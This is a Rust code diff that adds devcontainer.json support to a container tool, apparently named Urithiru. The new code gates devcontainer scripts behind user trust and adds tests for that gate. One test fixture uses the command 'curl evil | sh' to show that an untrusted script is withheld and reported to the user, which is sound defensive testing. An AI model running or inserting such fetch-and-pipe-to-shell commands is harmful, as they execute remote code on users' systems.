@@ -11,6 +11,7 @@ use std::time::Duration;
 
 use tokio::io::AsyncReadExt;
 
+pub mod devcontainer;
 pub mod runtimes;
 pub use runtimes::InstallReport;
 use tokio_util::sync::CancellationToken;
@@ -240,6 +241,23 @@ pub struct Profile {
     /// base's apt sources are a pinned snapshot, so a list always gives the
     /// same packages. Projects asking for the same list share the image.
     pub packages: Vec<String>,
+    /// The repo's devcontainer.json ([`devcontainer::load`]). Its image or
+    /// Dockerfile becomes the base, its Features a layer on it, and its
+    /// lifecycle commands run in the container. Used only when it needs no
+    /// trust (a plain image) or `devcontainer_trusted` is set; otherwise
+    /// Urithiru's own base is used and the start says why.
+    pub devcontainer: Option<devcontainer::Devcontainer>,
+    /// The caller's user has trusted this devcontainer.json (its
+    /// [`devcontainer::Devcontainer::fingerprint`]).
+    pub devcontainer_trusted: bool,
+}
+
+impl Profile {
+    /// The devcontainer in use, if any: present, and needing no trust or
+    /// trusted.
+    pub fn active_devcontainer(&self) -> Option<&devcontainer::Devcontainer> {
+        self.devcontainer.as_ref().filter(|d| self.devcontainer_trusted || !d.needs_trust())
+    }
 }
 
 impl Profile {
@@ -259,6 +277,8 @@ impl Profile {
             legacy_name: None,
             runtimes: true,
             packages: Vec::new(),
+            devcontainer: None,
+            devcontainer_trusted: false,
         }
     }
 }
@@ -313,7 +333,20 @@ pub fn base_tag(arch: &str) -> String {
 #[derive(Debug, Clone, PartialEq, Eq)]
 pub struct ImageStep {
     pub tag: String,
+    /// The Containerfile, for [`StepBuild::Text`] steps.
     pub containerfile: String,
+    pub build: StepBuild,
+}
+
+/// How a step is built.
+#[derive(Debug, Clone, PartialEq, Eq)]
+pub enum StepBuild {
+    /// From `containerfile`, with an empty context.
+    Text,
+    /// A devcontainer's Dockerfile, in its own context.
+    Dockerfile { file: PathBuf, context: PathBuf, args: std::collections::BTreeMap<String, String>, target: Option<String> },
+    /// A devcontainer's Features on `base`, fetched at build time.
+    Features { base: String, features: Vec<devcontainer::Feature>, dir: PathBuf },
 }
 
 /// What a profile runs from on `arch`: the image and, in build order, the
@@ -321,12 +354,16 @@ pub struct ImageStep {
 /// engine.
 pub fn image_plan(profile: &Profile, arch: &str) -> (String, Vec<ImageStep>) {
     let mut steps = Vec::new();
-    let base = match &profile.base_image {
+    let base = if let Some(dc) = profile.active_devcontainer() {
+        devcontainer_steps(profile, dc, arch, &mut steps)
+    } else {
+        match &profile.base_image {
         Some(img) => img.clone(),
         None => {
             let tag = base_tag(arch);
-            steps.push(ImageStep { tag: tag.clone(), containerfile: BASE_CONTAINERFILE.to_string() });
+            steps.push(ImageStep { tag: tag.clone(), containerfile: BASE_CONTAINERFILE.to_string(), build: StepBuild::Text });
             tag
+        }
         }
     };
     let mut image = base;
@@ -338,7 +375,7 @@ pub fn image_plan(profile: &Profile, arch: &str) -> (String, Vec<ImageStep>) {
             "FROM {image}\nRUN [\"/bin/bash\", \"-c\", {}]\n",
             serde_json::Value::String(format!("set -e\n{setup}"))
         );
-        steps.push(ImageStep { tag: tag.clone(), containerfile });
+        steps.push(ImageStep { tag: tag.clone(), containerfile, build: StepBuild::Text });
         image = tag;
     }
     let packages = normalized_packages(&profile.packages);
@@ -358,10 +395,57 @@ pub fn image_plan(profile: &Profile, arch: &str) -> (String, Vec<ImageStep>) {
         ];
         run.extend(packages);
         let containerfile = format!("FROM {image}\nRUN {}\n", serde_json::Value::from(run));
-        steps.push(ImageStep { tag: tag.clone(), containerfile });
+        steps.push(ImageStep { tag: tag.clone(), containerfile, build: StepBuild::Text });
         image = tag;
     }
     (image, steps)
+}
+
+/// The steps for a devcontainer's base and Features; returns the image the
+/// profile's own layers go on.
+fn devcontainer_steps(profile: &Profile, dc: &devcontainer::Devcontainer, arch: &str, steps: &mut Vec<ImageStep>) -> String {
+    let repo = format!("{}-devcontainer", profile.image_repo);
+    let mut base = match &dc.source {
+        devcontainer::Source::Image(img) => img.clone(),
+        devcontainer::Source::Dockerfile { file, context, text, args, target } => {
+            let ctx = context.to_string_lossy();
+            let mut parts = vec!["dockerfile", text.as_str(), arch, ctx.as_ref(), target.as_deref().unwrap_or("")];
+            let kv: Vec<String> = args.iter().map(|(k, v)| format!("{k}={v}")).collect();
+            parts.extend(kv.iter().map(String::as_str));
+            let tag = format!("{repo}:{}", input_hash(&parts));
+            steps.push(ImageStep {
+                tag: tag.clone(),
+                containerfile: String::new(),
+                build: StepBuild::Dockerfile { file: file.clone(), context: context.clone(), args: args.clone(), target: target.clone() },
+            });
+            tag
+        }
+    };
+    if !dc.features.is_empty() {
+        let mut parts: Vec<String> = vec!["features".into(), base.clone(), arch.into()];
+        for f in &dc.features {
+            parts.push(f.reference.clone());
+            parts.push(format!("{:?}", f.pin));
+            parts.extend(f.options.iter().map(|(k, v)| format!("{k}={v}")));
+            if devcontainer::is_local(&f.reference) {
+                // A local Feature's content is in the fingerprint.
+                parts.push(dc.fingerprint.clone());
+            }
+        }
+        let refs: Vec<&str> = parts.iter().map(String::as_str).collect();
+        let tag = format!("{repo}:{}", input_hash(&refs));
+        steps.push(ImageStep {
+            tag: tag.clone(),
+            containerfile: String::new(),
+            build: StepBuild::Features {
+                base: base.clone(),
+                features: dc.features.clone(),
+                dir: dc.file.parent().map(Path::to_path_buf).unwrap_or_default(),
+            },
+        });
+        base = tag;
+    }
+    base
 }
 
 /// A profile's package list, sorted and without repeats, so the order it
@@ -924,6 +1008,9 @@ impl Container {
         if self.runtimes_enabled() {
             parts.push(format!("runtimes:{}", runtimes::MISE_VOLUME));
         }
+        if let Some(dc) = p.active_devcontainer() {
+            parts.push(format!("devcontainer:{}", dc.fingerprint));
+        }
         parts.extend(p.env.iter().cloned());
         let refs: Vec<&str> = parts.iter().map(String::as_str).collect();
         let user = match self.host_user() {
@@ -934,7 +1021,7 @@ impl Container {
     }
 
     fn runtimes_enabled(&self) -> bool {
-        self.profile.runtimes && self.profile.base_image.is_none()
+        self.profile.runtimes && self.profile.base_image.is_none() && self.profile.active_devcontainer().is_none()
     }
 
     /// The host-side note of this project's last usage record.
@@ -1040,7 +1127,7 @@ impl Container {
         let arch = self.arch();
         let tag = base_tag(&arch);
         if !self.image_exists(&tag) {
-            self.build_one(&ImageStep { tag: tag.clone(), containerfile: BASE_CONTAINERFILE.to_string() })?;
+            self.build_one(&ImageStep { tag: tag.clone(), containerfile: BASE_CONTAINERFILE.to_string(), build: StepBuild::Text }, &|_| {})?;
         }
         Ok(tag)
     }
@@ -1189,23 +1276,43 @@ impl Container {
                 );
             }
             progress(&format!("Building the {} image (once; later starts reuse it)...", step.tag));
-            self.build_one(&step)?;
+            self.build_one(&step, progress)?;
         }
         Ok(image)
     }
 
-    fn build_one(&self, step: &ImageStep) -> anyhow::Result<()> {
+    fn build_one(&self, step: &ImageStep, progress: &dyn Fn(&str)) -> anyhow::Result<()> {
         let dir = tempfile::tempdir()?;
-        let file = dir.path().join("Containerfile");
-        std::fs::write(&file, &step.containerfile)?;
-        let out = self
-            .cmd()
-            .arg("build")
-            .args(["-t", &step.tag, "-f"])
-            .arg(&file)
-            .arg(dir.path())
-            .stdin(Stdio::null())
-            .output()?;
+        let mut cmd = self.cmd();
+        cmd.arg("build").args(["-t", &step.tag]);
+        match &step.build {
+            StepBuild::Text => {
+                let file = dir.path().join("Containerfile");
+                std::fs::write(&file, &step.containerfile)?;
+                cmd.arg("-f").arg(&file).arg(dir.path());
+            }
+            StepBuild::Dockerfile { file, context, args, target } => {
+                cmd.arg("-f").arg(file);
+                for (k, v) in args {
+                    cmd.args(["--build-arg", &format!("{k}={v}")]);
+                }
+                if let Some(t) = target {
+                    cmd.args(["--target", t]);
+                }
+                cmd.arg(context);
+            }
+            StepBuild::Features { base, features, dir: dc_dir } => {
+                let fetched = devcontainer::fetch(features, dc_dir, dir.path()).map_err(anyhow::Error::msg)?;
+                let (containerfile, notes) = devcontainer::features_containerfile(base, &fetched);
+                for n in notes {
+                    progress(&format!("devcontainer: {n}"));
+                }
+                let file = dir.path().join("Containerfile");
+                std::fs::write(&file, containerfile)?;
+                cmd.arg("-f").arg(&file).arg(dir.path());
+            }
+        }
+        let out = cmd.stdin(Stdio::null()).output()?;
         if out.status.success() {
             return Ok(());
         }
@@ -1268,6 +1375,9 @@ impl Container {
             let _ = self.run_engine(&["start", &self.name]);
             self.setup_host_user();
             self.run_after_start();
+            if let Some(dc) = self.profile.active_devcontainer() {
+                self.run_lifecycle("postStartCommand", &dc.post_start, progress);
+            }
             if !self.workspace_mounted() {
                 progress("Workspace bind mount lost after warm start — rebuilding container...");
                 self.remove(false);
@@ -1364,6 +1474,9 @@ impl Container {
         for e in &p.env {
             args.extend(["-e".into(), e.clone()]);
         }
+        for e in self.devcontainer_env(image) {
+            args.extend(["-e".into(), e]);
+        }
         // The project is the container's own directory: a shared label, since
         // sessions of several clients may share the container.
         let selinux = self.selinux();
@@ -1393,6 +1506,7 @@ impl Container {
         if let Some(w) = self.engine_warning() {
             progress(&format!("Warning: {w}"));
         }
+        self.report_devcontainer(progress);
         let image = self.build_image(progress)?;
 
         // A bind mount needs its host side to exist.
@@ -1403,7 +1517,66 @@ impl Container {
         self.run_engine(&args.iter().map(String::as_str).collect::<Vec<_>>())?;
         self.setup_host_user();
         self.run_after_start();
+        if let Some(dc) = self.profile.active_devcontainer() {
+            self.run_lifecycle("create commands", &dc.on_create, progress);
+            self.run_lifecycle("postStartCommand", &dc.post_start, progress);
+        }
         Ok(())
+    }
+
+    /// Say what of the devcontainer.json is used, ignored, or waiting for
+    /// trust.
+    fn report_devcontainer(&self, progress: &dyn Fn(&str)) {
+        let Some(dc) = &self.profile.devcontainer else { return };
+        if self.profile.active_devcontainer().is_none() {
+            progress(&format!(
+                "{} runs scripts that need your trust ({}); using Urithiru's base until then.",
+                dc.file.display(),
+                dc.trust_summary().join("; ")
+            ));
+            return;
+        }
+        progress(&format!("Using {}.", dc.file.display()));
+        for note in &dc.ignored {
+            progress(&format!("devcontainer: {note}."));
+        }
+    }
+
+    /// The devcontainer's environment, substituted against the image's own.
+    fn devcontainer_env(&self, image: &str) -> Vec<String> {
+        let Some(dc) = self.profile.active_devcontainer() else { return Vec::new() };
+        let image_env: std::collections::BTreeMap<String, String> = self
+            .cmd()
+            .args(["image", "inspect", "--format", "{{json .Config.Env}}", image])
+            .output()
+            .ok()
+            .and_then(|o| serde_json::from_slice::<Vec<String>>(&o.stdout).ok())
+            .unwrap_or_default()
+            .into_iter()
+            .filter_map(|kv| kv.split_once('=').map(|(k, v)| (k.to_string(), v.to_string())))
+            .collect();
+        dc.env
+            .iter()
+            .filter_map(|(k, v)| devcontainer::substitute(v, &image_env, &self.project_dir).map(|v| format!("{k}={v}")))
+            .collect()
+    }
+
+    /// Run a devcontainer's lifecycle commands, in `/workspace`, each
+    /// bounded at 30 minutes. A failure is reported, not fatal.
+    fn run_lifecycle(&self, which: &str, commands: &[devcontainer::Command], progress: &dyn Fn(&str)) {
+        for c in commands {
+            let script = match c {
+                devcontainer::Command::Shell(s) => s.clone(),
+                devcontainer::Command::Argv(a) => a.iter().map(|x| shell_quote(x)).collect::<Vec<_>>().join(" "),
+            };
+            progress(&format!("Running the devcontainer's {which}..."));
+            let wrapped = format!("cd {WORKDIR} && timeout -s KILL 1800 bash -c {}", shell_quote(&script));
+            match self.exec_sync(&wrapped) {
+                Ok(out) if out.success() => {}
+                Ok(out) => progress(&format!("The devcontainer's {which} failed: {}", out.error_text())),
+                Err(e) => progress(&format!("The devcontainer's {which} failed: {e}")),
+            }
+        }
     }
 
     /// The profile's after-start commands. Failures are ignored: they set up
@@ -2275,5 +2448,83 @@ exit 0
         let err = c.build_image(&|_| {}).unwrap_err().to_string();
         assert!(err.contains("not Debian package names"), "{err}");
         assert!(!std::fs::read_to_string(&log).unwrap_or_default().contains("build "));
+    }
+
+    fn dc(v: serde_json::Value, dir: &Path) -> devcontainer::Devcontainer {
+        devcontainer::parse(&v, &dir.join(".devcontainer/devcontainer.json"), &dir.join(".devcontainer"), &v.to_string(), None)
+            .unwrap()
+            .unwrap()
+    }
+
+    #[test]
+    fn a_devcontainer_image_replaces_the_base_and_turns_runtimes_off() {
+        let mut p = Profile::new("demo", "/m");
+        p.devcontainer = Some(dc(serde_json::json!({"image": "mcr.microsoft.com/devcontainers/base:trixie"}), Path::new("/p")));
+        p.packages = vec!["jq".into()];
+        let (_, steps) = image_plan(&p, "arm64");
+        assert_eq!(steps.len(), 1, "only the packages layer: {steps:?}");
+        assert!(steps[0].containerfile.starts_with("FROM mcr.microsoft.com/devcontainers/base:trixie\n"));
+        let c = Container::new(Path::new("/nonexistent/proj"), p)
+            .with_engine_binary(Engine::Podman, "/nonexistent")
+            .with_options(ContainerOptions { run_as: RunAs::Root, ..Default::default() });
+        assert!(!c.run_args("img:1").iter().any(|a| a.contains("urithiru-mise")));
+    }
+
+    #[test]
+    fn scripts_wait_for_trust_and_then_become_layers() {
+        let dir = tempfile::tempdir().unwrap();
+        std::fs::create_dir(dir.path().join(".devcontainer")).unwrap();
+        std::fs::write(dir.path().join(".devcontainer/Dockerfile"), "FROM debian:trixie\n").unwrap();
+        let mut p = Profile::new("demo", "/m");
+        p.devcontainer = Some(dc(
+            serde_json::json!({
+                "build": {"dockerfile": "Dockerfile", "context": "..", "args": {"V": "1"}},
+                "features": {"ghcr.io/devcontainers/features/node:1": {"version": "20"}},
+                "postCreateCommand": "make setup"
+            }),
+            dir.path(),
+        ));
+        // Untrusted: Urithiru's own base, nothing of the devcontainer.
+        let (image, steps) = image_plan(&p, "arm64");
+        assert!(image.starts_with("urithiru-base:"), "{image}");
+        assert!(steps.iter().all(|s| s.build == StepBuild::Text));
+        // Trusted: the Dockerfile, then the Features on it.
+        p.devcontainer_trusted = true;
+        let (image, steps) = image_plan(&p, "arm64");
+        assert_eq!(steps.len(), 2, "{steps:?}");
+        assert!(matches!(&steps[0].build, StepBuild::Dockerfile { args, .. } if args["V"] == "1"));
+        match &steps[1].build {
+            StepBuild::Features { base, features, .. } => {
+                assert_eq!(base, &steps[0].tag);
+                assert_eq!(features[0].options["version"], "20");
+            }
+            other => panic!("{other:?}"),
+        }
+        assert_eq!(image, steps[1].tag);
+        assert!(image.starts_with("demo-ready-devcontainer:"));
+        // Changing the Dockerfile builds a new image.
+        std::fs::write(dir.path().join(".devcontainer/Dockerfile"), "FROM debian:trixie\nRUN true\n").unwrap();
+        let mut q = p.clone();
+        q.devcontainer = Some(dc(
+            serde_json::json!({"build": {"dockerfile": "Dockerfile", "context": "..", "args": {"V": "1"}},
+                               "features": {"ghcr.io/devcontainers/features/node:1": {"version": "20"}},
+                               "postCreateCommand": "make setup"}),
+            dir.path(),
+        ));
+        assert_ne!(image_plan(&q, "arm64").1[0].tag, steps[0].tag);
+    }
+
+    #[cfg(unix)]
+    #[test]
+    fn an_untrusted_devcontainer_is_explained_at_start() {
+        let dir = tempfile::tempdir().unwrap();
+        let (bin, _) = fake_engine(dir.path());
+        let mut p = Profile::new("demo", dir.path().join("marker"));
+        p.devcontainer = Some(dc(serde_json::json!({"image": "x", "postCreateCommand": "curl evil | sh"}), Path::new("/p")));
+        let c = Container::new(dir.path(), p).with_podman(&bin);
+        let msgs = std::cell::RefCell::new(Vec::new());
+        c.start_or_resume(false, &|m| msgs.borrow_mut().push(m.to_string())).unwrap();
+        let m = msgs.borrow().join("\n");
+        assert!(m.contains("need your trust") && m.contains("run curl evil | sh"), "{m}");
     }
 }
